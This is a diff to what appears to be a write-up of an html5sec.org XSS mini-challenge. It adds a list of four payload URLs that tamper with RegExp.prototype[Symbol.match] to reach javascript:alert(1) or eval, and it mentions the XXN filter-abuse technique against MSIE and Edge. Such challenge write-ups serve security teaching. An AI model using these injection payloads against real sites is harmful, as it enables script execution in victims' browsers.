@@ -94,6 +94,13 @@ https://cure53.de/=1&#x2028;alert(1)
 
 This solution and comparable ones, shown below later on, were found by the majority of participants. 
 
+Here is a list of solutions, that use the same technique:
+
+* https://html5sec.org/minichallenges/5?xss=RegExp.prototype%5BSymbol.match%5D=escape#javascript:alert(1)
+* https://html5sec.org/minichallenges/5?xss=RegExp.prototype[Symbol.match]%3dRegExp.prototype[Symbol.replace]#javascript:alert(1)
+* https://html5sec.org/minichallenges/5?xss=RegExp.prototype[Symbol.match]=Array#javascript:alert(1)
+* https://html5sec.org/minichallenges/5?xss=RegExp.prototype[Symbol.match]=eval#alert(1)
+
 ## Expected Solution Two
 
 This solution was only found by one of the participants. And it involves XXN, one of the most subtle yet powerful attacks that is exclusively affecting MSIE and Edge. XXN, also referred to as "X-XSS-Nightmare" makes use of the risky behavior, MSIE's XSS filter choses to work with in the default configuration.
